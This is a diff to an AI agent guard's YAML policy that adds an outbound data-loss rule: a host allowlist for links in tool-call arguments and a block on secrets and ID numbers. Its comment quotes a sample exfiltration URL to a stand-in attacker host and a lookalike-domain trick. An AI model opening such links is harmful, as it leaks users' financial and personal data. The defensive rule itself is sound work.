@@ -51,3 +51,14 @@ rules:
     when:
       to_domain_not_in: [example.com, lnmiit.ac.in, tatapower.com]
     decision: deny
+
+# M8: outbound checks (see src/asg/dlp.py). Every http/https link inside a tool call's
+# arguments must point to one of these hosts or a real sub-site of it
+# (www.tatapower.com is fine; tatapower.com.evil.io is not). Anything else is blocked,
+# because just opening https://evil-audit.com/check?d=<balance> hands the data over.
+# Secrets, card numbers, Aadhaar and PAN numbers are blocked wherever they go.
+dlp:
+  allowed_url_hosts:
+    - example.com # news.example.com in the demo web server
+    - lnmiit.ac.in
+    - tatapower.com # www.tatapower.com/pay-bill in the demo web server
